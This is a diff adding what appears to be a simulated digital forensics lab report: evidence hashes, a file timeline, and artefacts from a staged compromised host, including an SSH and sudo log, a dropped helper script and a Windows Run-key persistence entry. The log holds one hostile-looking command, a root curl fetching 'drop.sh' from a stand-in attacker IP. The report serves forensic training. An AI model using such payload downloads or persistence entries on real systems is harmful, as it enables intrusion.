@@ -1,0 +1,20 @@
+=== 1. HASH & INTEGRITY LOG ===
+33a4f02aaddc9b3767aa5589cf2108eefd9f8a9b0ed77fd581d732f799c1b481  /home/ace/forensics_lab/compromised_host.img
+4b244a6d255af7bc73db9be2b1f67df12712f37ba8608b38c5fe6f8b3d90c221  /home/ace/forensics_lab/working_copy.img
+-r--r--r-- 1 ace ace 16777216 Dec  8 17:55 /home/ace/forensics_lab/compromised_host.img
+-rw-rw-r-- 1 ace ace 16777216 Dec  8 17:55 /home/ace/forensics_lab/working_copy.img
+=== 2. TIMELINE & ARTEFACT EXTRACTION (FROM WORKING COPY) ===
+2026-12-08 17:55:53.492083096 +0300 | /home/ace/forensics_lab/mnt/var/log/auth_sim.log | mode=644 | uid=0 | size=241
+2026-12-08 17:13:05.000000000 +0300 | /home/ace/forensics_lab/mnt/home/svc_backup/.update_helper.sh | mode=755 | uid=0 | size=64
+2026-12-08 17:55:53.591573272 +0300 | /home/ace/forensics_lab/mnt/etc/registry_hive_sim/ntuser_run_keys.txt | mode=644 | uid=0 | size=161
+--- auth_sim.log ---
+2026-12-08T14:10:00Z sshd[1042]: Accepted publickey for svc_backup from 192.168.150.99 port 51220
+2026-12-08T14:12:15Z sudo: svc_backup : TTY=pts/0 ; PWD=/home/svc_backup ; USER=root ; COMMAND=/bin/sh -c curl -s http://198.51.100.44/drop.sh
+--- .update_helper.sh ---
+#!/bin/sh
+echo "exfil_check" >> /home/svc_backup/.cache_run.log
+022663e0208afbb2700a609a84c5ebccc358bb454d8aab67b2f1f209eec55659  /home/ace/forensics_lab/mnt/home/svc_backup/.update_helper.sh
+--- registry/run artefact ---
+HKCU\Software\Microsoft\Windows\CurrentVersion\Run
+  Updater = C:\Users\svc_backup\AppData\Local\Temp\update_helper.sh
+LastWriteTimestamp = 2026-12-08T14:13:10Z
